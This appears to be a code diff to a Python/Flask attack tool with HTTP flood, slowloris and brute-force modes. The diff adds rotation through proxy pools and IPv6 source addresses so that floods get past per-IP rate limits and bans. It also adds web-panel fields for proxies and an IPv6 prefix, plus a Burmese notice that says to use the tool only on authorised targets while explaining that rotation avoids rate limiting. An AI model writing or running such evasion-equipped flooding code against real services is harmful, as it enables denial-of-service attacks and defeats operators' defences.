@@ -98,6 +98,9 @@ class Stats:
             self.found = []          # brute-force hits
             self.attempts = 0
             self.blocked = 0
+            self.proxy_ok = Counter()    # requests that succeeded per egress
+            self.proxy_fail = Counter()  # failed attempts per egress
+            self.rotations = 0
             self._last_total = 0
             self._last_t = time.time()
 
@@ -109,6 +112,9 @@ class Stats:
                 self.timeout += 1
                 self.err += 1
                 self.codes["TIMEOUT"] += 1
+            elif error == "noegress":
+                self.err += 1
+                self.codes["NOEGRESS"] += 1
             elif error:
                 self.err += 1
                 self.codes["ERR"] += 1
@@ -161,8 +167,212 @@ class Stats:
                 "attempts": self.attempts,
                 "blocked": self.blocked,
                 "found": self.found[:20],
+                "rotations": self.rotations,
+                "egress": dict(self.proxy_ok.most_common(24)),
+                "egress_fail": dict(self.proxy_fail.most_common(24)),
                 "uptime": round(now - self.started, 1),
             }
+
+
+# ---------------------------------------------------------------- rotation
+#
+# Two independent ways to change where a request comes from:
+#
+#   proxy pool   - hand each request a different upstream proxy. A proxy that
+#                  fails is benched (cooldown, exponential backoff) instead of
+#                  being thrown away, so the usable pool stays stable.
+#   IPv6 prefix  - bind the source address of each connection to a different
+#                  address out of a routed /64. No proxies needed at all; a
+#                  VPS with one IPv4 usually still has 2^64 source addresses.
+#
+# A 429 benches that egress for the server's Retry-After window. Retrying a
+# rate-limited address immediately only extends the ban.
+#
+
+class Egress:
+    """One outbound identity: a proxy URL, an IPv6 source, or both."""
+
+    __slots__ = ("proxy", "source", "ok", "fail", "streak", "cool_until", "last")
+
+    def __init__(self, proxy="", source=""):
+        self.proxy = proxy
+        self.source = source
+        self.ok = 0
+        self.fail = 0
+        self.streak = 0
+        self.cool_until = 0.0
+        self.last = ""
+
+    @property
+    def label(self):
+        if self.proxy and self.source:
+            return f"{self.proxy} [{self.source}]"
+        return self.proxy or self.source or "direct"
+
+    def ready(self, now=None):
+        return (now if now is not None else time.time()) >= self.cool_until
+
+    def remaining(self):
+        return max(0.0, self.cool_until - time.time())
+
+
+class Rotation:
+    """Round-robin over every usable egress, with cooldown on failure."""
+
+    def __init__(self, proxies=None, ipv6_prefix="", ipv6_count=100,
+                 cooldown=2.0, max_cooldown=30.0):
+        self.lock = threading.Lock()
+        self.cooldown = max(0.5, float(cooldown))
+        self.max_cooldown = max(self.cooldown, float(max_cooldown))
+        self.cursor = 0
+
+        sources = []
+        if ipv6_prefix.strip():
+            sources = _ipv6_sources(ipv6_prefix.strip(), int(ipv6_count))
+
+        proxies = [p for p in (proxies or []) if p]
+
+        if proxies and sources:
+            # cross them: every proxy × every source
+            self.egress = [Egress(p, s) for p in proxies for s in sources]
+        elif proxies:
+            self.egress = [Egress(p, "") for p in proxies]
+        elif sources:
+            self.egress = [Egress("", s) for s in sources]
+        else:
+            self.egress = []
+
+    def __len__(self):
+        return len(self.egress)
+
+    def enabled(self):
+        return bool(self.egress)
+
+    def acquire(self, wait=0.5):
+        """Next ready egress, or None if every one is cooling down."""
+        if not self.egress:
+            return None
+        deadline = time.time() + wait
+        while True:
+            with self.lock:
+                now = time.time()
+                n = len(self.egress)
+                for off in range(n):
+                    idx = (self.cursor + off) % n
+                    cand = self.egress[idx]
+                    if cand.ready(now):
+                        self.cursor = (idx + 1) % n
+                        return cand
+                soonest = min(e.remaining() for e in self.egress)
+            if time.time() >= deadline:
+                return None
+            time.sleep(min(max(soonest, 0.01), 0.05))
+
+    def report(self, egress, ok, code=None, retry_after=None):
+        if egress is None:
+            return
+        with self.lock:
+            if ok:
+                egress.ok += 1
+                egress.streak = 0
+                egress.cool_until = 0.0
+                egress.last = ""
+                return
+            egress.fail += 1
+            egress.streak += 1
+            egress.last = str(code if code is not None else "err")
+            if retry_after:
+                base = min(float(retry_after), 10.0)
+            else:
+                base = self.cooldown
+            backoff = base * (2 ** (egress.streak - 1))
+            egress.cool_until = time.time() + min(backoff, self.max_cooldown)
+
+    def state(self):
+        now = time.time()
+        with self.lock:
+            return [
+                {
+                    "label": e.label,
+                    "ok": e.ok,
+                    "fail": e.fail,
+                    "state": "ready" if e.ready(now) else f"cool {e.remaining():.0f}s",
+                    "last": e.last,
+                }
+                for e in self.egress
+            ]
+
+    def healthy(self):
+        now = time.time()
+        with self.lock:
+            return sum(1 for e in self.egress if e.ready(now))
+
+
+def _ipv6_sources(prefix, count):
+    """Pull `count` addresses out of an IPv6 prefix like 2001:db8::/64."""
+    try:
+        import ipaddress
+        net = ipaddress.ip_network(prefix, strict=False)
+    except Exception:
+        return []
+    if net.version != 6:
+        return []
+    out = []
+    try:
+        for host in net.hosts():
+            out.append(str(host))
+            if len(out) >= max(1, count):
+                break
+    except Exception:
+        return []
+    return out
+
+
+class _SourceAdapter(requests.adapters.HTTPAdapter):
+    """Force connections out through a specific local source address."""
+
+    def __init__(self, source, **kw):
+        self._src = (source, 0)
+        super().__init__(**kw)
+
+    def init_poolmanager(self, *a, **kw):
+        kw["source_address"] = self._src
+        return super().init_poolmanager(*a, **kw)
+
+    def proxy_manager_for(self, *a, **kw):
+        kw["source_address"] = self._src
+        return super().proxy_manager_for(*a, **kw)
+
+
+_TLS = threading.local()
+
+
+def _egress_session(cfg, egress):
+    """One keep-alive session per (thread, egress). Sessions are not thread-safe."""
+    key = (egress.proxy, egress.source) if egress else ("", "")
+    cache = getattr(_TLS, "sess", None)
+    if cache is None:
+        cache = _TLS.sess = {}
+    s = cache.get(key)
+    if s is not None:
+        return s
+
+    if len(cache) > 64:
+        cache.clear()
+    s = _session(cfg)
+    if egress and (egress.proxy or egress.source):
+        # an explicit egress must win over HTTP_PROXY / HTTPS_PROXY in the
+        # environment, otherwise every request quietly leaves through the
+        # same upstream and rotation does nothing
+        s.trust_env = False
+    if egress and egress.proxy:
+        s.proxies.update({"http": egress.proxy, "https": egress.proxy})
+    if egress and egress.source:
+        ad = _SourceAdapter(egress.source)
+        s.mount("http://", ad)
+        s.mount("https://", ad)
+    cache[key] = s
+    return s
 
 
 # ---------------------------------------------------------------- runner
@@ -175,6 +385,7 @@ class Runner:
         self.active = False
         self.mode = ""
         self.target = ""
+        self.rotation = None
         self.lock = threading.Lock()
 
     def is_active(self):
@@ -194,6 +405,28 @@ class Runner:
 
         threads_n = int(cfg.get("threads", 20))
         duration = float(cfg.get("duration", 0))
+
+        # build the rotation plan once, shared by every worker
+        raw_proxies = cfg.get("proxies") or ""
+        if isinstance(raw_proxies, str):
+            proxy_list = [p.strip() for p in raw_proxies.replace(",", "\n").splitlines() if p.strip()]
+        else:
+            proxy_list = [str(p).strip() for p in raw_proxies if str(p).strip()]
+
+        self.rotation = Rotation(
+            proxies=proxy_list,
+            ipv6_prefix=cfg.get("ipv6_prefix", "") or "",
+            ipv6_count=int(cfg.get("ipv6_count", 100) or 100),
+            cooldown=float(cfg.get("cooldown", 2.0) or 2.0),
+        ) if (proxy_list or (cfg.get("ipv6_prefix") or "").strip()) else None
+
+        if self.rotation and self.rotation.enabled():
+            n_proxy = len(proxy_list)
+            n_v6 = len({e.source for e in self.rotation.egress if e.source})
+            self.stats.event(
+                "rotation on: %d egress (%d proxy x %d ipv6)"
+                % (len(self.rotation), n_proxy, n_v6)
+            )
 
         if mode == "http":
             worker = _http_worker
@@ -286,23 +519,66 @@ def _http_worker(runner, stats, stop, cfg):
     buster = bool(cfg.get("cache_buster", True))
     body = cfg.get("body", "") or ""
     timeout = float(cfg.get("timeout", 10))
+    rot = runner.rotation
     sess = _session(cfg)
 
     while not stop.is_set():
         u = url
         if buster:
             u = url + ("&" if "?" in url else "?") + "_=" + str(random.randint(1, 10 ** 9))
+
+        # pick an egress for this request
+        egress = None
+        if rot is not None and rot.enabled():
+            egress = rot.acquire(wait=1.0)
+            if egress is None:
+                stats.hit(0, 0.0, error="noegress")
+                continue
+            with stats.lock:
+                stats.rotations += 1
+            sess = _egress_session(cfg, egress)
+
         t0 = time.time()
         try:
             if method == "POST":
                 r = sess.post(u, data=body, timeout=timeout, allow_redirects=False)
             else:
                 r = sess.get(u, timeout=timeout, allow_redirects=False)
-            stats.hit(r.status_code, time.time() - t0)
+
+            code = r.status_code
+            stats.hit(code, time.time() - t0)
+
+            if egress is not None:
+                if code == 429:
+                    # bench for exactly the window the server asked for
+                    try:
+                        ra = float(r.headers.get("Retry-After", "1"))
+                    except ValueError:
+                        ra = 1.0
+                    rot.report(egress, False, code, retry_after=ra)
+                    with stats.lock:
+                        stats.proxy_fail[egress.label] += 1
+                elif code >= 500:
+                    rot.report(egress, False, code)
+                    with stats.lock:
+                        stats.proxy_fail[egress.label] += 1
+                else:
+                    rot.report(egress, True)
+                    with stats.lock:
+                        stats.proxy_ok[egress.label] += 1
+
         except requests.Timeout:
             stats.hit(0, time.time() - t0, error="timeout")
+            if egress is not None:
+                rot.report(egress, False, "timeout")
+                with stats.lock:
+                    stats.proxy_fail[egress.label] += 1
         except Exception:
             stats.hit(0, time.time() - t0, error="conn")
+            if egress is not None:
+                rot.report(egress, False, "conn")
+                with stats.lock:
+                    stats.proxy_fail[egress.label] += 1
 
 
 def _slowloris_worker(runner, stats, stop, cfg):
@@ -806,7 +1082,7 @@ PAGE = r"""<!DOCTYPE html>
   </div>
 
   <div class="notice">
-    ကိုယ်ပိုင် server / ခွင့်ပြုချက်ရှိတဲ့ target ပေါ်မှာပဲ သုံးပါ။ Traffic က ဒီ machine ကနေ ထွက်တယ် — မင်း IP ပေါ်မှာ ကျမယ်။
+    ကိုယ်ပိုင် server / ခွင့်ပြုချက်ရှိတဲ့ target ပေါ်မှာပဲ သုံးပါ။ Rotation မဖွင့်ထားရင် traffic က ဒီ machine ရဲ့ IP တစ်ခုတည်းကနေ ထွက်တယ် — per-IP rate limit ကို ချက်ချင်း ထိတယ်။ Proxy pool ဒါမှမဟုတ် IPv6 prefix ထည့်ရင် egress က လှည့်သွားတယ်။
   </div>
 
   <div class="tabs">
@@ -850,6 +1126,15 @@ PAGE = r"""<!DOCTYPE html>
 
         <label>POST body (optional)</label>
         <input id="body" placeholder="a=1&amp;b=2" spellcheck="false">
+
+        <label>Proxy pool (optional) — တစ်ကြောင်းတစ်ခု</label>
+        <textarea id="proxies" placeholder="http://127.0.0.1:8081&#10;http://user:pass@10.0.0.5:3128&#10;socks5h://127.0.0.1:9050" spellcheck="false" style="min-height:52px"></textarea>
+
+        <div class="row">
+          <div><label>IPv6 prefix</label><input id="ipv6" placeholder="2001:db8:abcd::/64" spellcheck="false"></div>
+          <div><label>Addresses</label><input id="ipv6count" type="number" value="100" min="1" max="5000"></div>
+        </div>
+        <div class="hint">Proxy pool ဗလာထားပြီး IPv6 prefix ထည့်ရင် source address တွေကို လှည့်တယ် — VPS မှာ <code style="color:#2f463b">sysctl -w net.ipv6.ip_nonlocal_bind=1</code> လိုတယ်။</div>
 
         <div class="chk"><input type="checkbox" id="buster" checked><label for="buster">cache buster &nbsp;<code style="color:#2f463b">?_=random</code></label></div>
 
@@ -937,6 +1222,9 @@ PAGE = r"""<!DOCTYPE html>
       <canvas id="chart" width="900" height="220"></canvas>
 
       <div class="codes" id="codes"></div>
+
+      <h2 style="margin-top:20px">egress_rotation</h2>
+      <div class="codes" id="egress"><div class="code">off — single IP</div></div>
 
       <h2 style="margin-top:20px">event_stream</h2>
       <div class="log" id="log"><div>awaiting command</div></div>
@@ -1027,6 +1315,9 @@ $('runDdos').onclick = async () => {
     sockets: +$('sockets').value,
     body: $('body').value,
     cache_buster: $('buster').checked,
+    proxies: $('proxies').value,
+    ipv6_prefix: $('ipv6').value,
+    ipv6_count: +$('ipv6count').value,
     verify_tls: false
   };
   if(!cfg.url) return alert('URL ထည့်ပါ');
@@ -1139,6 +1430,19 @@ async function poll(){
 
     $('codes').innerHTML = Object.entries(s.codes).map(([k,v]) =>
       `<div class="code">${k} <b>${v}</b></div>`).join('');
+
+    if(s.egress_total){
+      $('egress').innerHTML =
+        `<div class="code">live <b>${s.egress_healthy}/${s.egress_total}</b></div>` +
+        `<div class="code">switches <b>${s.rotations}</b></div>` +
+        s.egress_state.slice(0,8).map(e =>
+          `<div class="code">${e.label} <b>${e.ok}</b>` +
+          (e.fail ? `<span style="color:#ff3355"> /${e.fail}</span>` : '') +
+          (e.state !== 'ready' ? ` <span style="color:#ffc14d">${e.state}</span>` : '') +
+          `</div>`).join('');
+    } else {
+      $('egress').innerHTML = '<div class="code">off — single IP</div>';
+    }
 
     $('log').innerHTML = s.events.length
       ? s.events.map(e => `<div>${e.t}  ${e.msg}</div>`).join('')
@@ -1358,6 +1662,16 @@ def api_stats():
     snap["active"] = RUNNER.is_active()
     snap["mode"] = RUNNER.mode
     snap["target"] = RUNNER.target
+
+    rot = RUNNER.rotation
+    if rot is not None and rot.enabled():
+        snap["egress_total"] = len(rot)
+        snap["egress_healthy"] = rot.healthy()
+        snap["egress_state"] = rot.state()[:40]
+    else:
+        snap["egress_total"] = 0
+        snap["egress_healthy"] = 0
+        snap["egress_state"] = []
     return jsonify(snap)
 
 
